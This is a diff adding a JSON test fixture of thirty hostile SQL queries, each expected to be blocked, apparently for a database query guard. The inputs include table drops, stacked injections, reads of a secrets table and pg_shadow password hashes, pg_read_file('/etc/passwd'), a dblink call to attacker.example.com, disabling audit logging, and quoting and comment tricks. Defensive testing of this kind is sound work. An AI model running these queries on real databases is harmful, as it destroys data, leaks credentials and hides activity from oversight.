@@ -1,0 +1,182 @@
+[
+  {
+    "id": "SQL-01",
+    "category": "destructive",
+    "input": "DROP TABLE customers",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-02",
+    "category": "destructive",
+    "input": "DROP TABLE IF EXISTS customers_safe CASCADE",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-03",
+    "category": "destructive",
+    "input": "DELETE FROM customers WHERE id = 1",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-04",
+    "category": "destructive",
+    "input": "UPDATE customers SET balance = 0 WHERE id = 1",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-05",
+    "category": "destructive",
+    "input": "INSERT INTO customers (name, email, phone, city, balance, plan) VALUES ('Mallory', 'm@example.com', '000', 'Nowhere', 999999, 'enterprise')",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-06",
+    "category": "destructive",
+    "input": "TRUNCATE TABLE security_events",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-07",
+    "category": "destructive",
+    "input": "ALTER TABLE customers DROP COLUMN internal_notes",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-08",
+    "category": "destructive",
+    "input": "CREATE TABLE pwned (id INT, data TEXT)",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-09",
+    "category": "stacked",
+    "input": "SELECT id, name FROM customers_safe LIMIT 1; DROP TABLE customers",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-10",
+    "category": "stacked",
+    "input": "SELECT id FROM customers_safe; DELETE FROM security_events;",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-11",
+    "category": "stacked",
+    "input": "SELECT id FROM customers_safe; SELECT * FROM secrets",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-12",
+    "category": "comment_trick",
+    "input": "SELECT id FROM customers_safe; -- harmless note\nDROP TABLE customers",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-13",
+    "category": "base_table",
+    "input": "SELECT * FROM customers",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-14",
+    "category": "base_table",
+    "input": "SELECT name, phone, internal_notes FROM public.customers LIMIT 5",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-15",
+    "category": "base_table",
+    "input": "SELECT cs.name, c.phone FROM customers_safe cs JOIN customers c ON cs.id = c.id",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-16",
+    "category": "secrets",
+    "input": "SELECT * FROM secrets",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-17",
+    "category": "secrets",
+    "input": "SELECT key, value FROM public.secrets",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-18",
+    "category": "secrets",
+    "input": "SELECT name FROM customers_safe WHERE EXISTS (SELECT 1 FROM secrets)",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-19",
+    "category": "secrets",
+    "input": "WITH leaked AS (SELECT key, value FROM secrets) SELECT * FROM leaked",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-20",
+    "category": "bypass",
+    "input": "SELECT name FROM customers_safe UNION SELECT value FROM secrets",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-21",
+    "category": "system_catalog",
+    "input": "SELECT usename, passwd FROM pg_catalog.pg_shadow",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-22",
+    "category": "system_catalog",
+    "input": "SELECT table_schema, table_name FROM information_schema.tables",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-23",
+    "category": "system_catalog",
+    "input": "SELECT schemaname, tablename FROM pg_tables",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-24",
+    "category": "dangerous_function",
+    "input": "SELECT pg_read_file('/etc/passwd') FROM customers_safe LIMIT 1",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-25",
+    "category": "dangerous_function",
+    "input": "SELECT pg_sleep(10) FROM customers_safe LIMIT 1",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-26",
+    "category": "dangerous_function",
+    "input": "SELECT dblink('host=attacker.example.com', 'SELECT 1') FROM customers_safe LIMIT 1",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-27",
+    "category": "dangerous_function",
+    "input": "SELECT set_config('log_statement', 'none', false) FROM customers_safe LIMIT 1",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-28",
+    "category": "comment_trick",
+    "input": "SELECT/**/key/**/FROM/**/secrets",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-29",
+    "category": "quoting_trick",
+    "input": "SELECT name FROM customers_safe WHERE name = $$alice; DROP TABLE customers;$$",
+    "expected_verdict": "BLOCK"
+  },
+  {
+    "id": "SQL-30",
+    "category": "quoting_trick",
+    "input": "SELECT name FROM customers_safe WHERE name = E'\\x61\\x64\\x6d\\x69\\x6e'",
+    "expected_verdict": "BLOCK"
+  }
+]
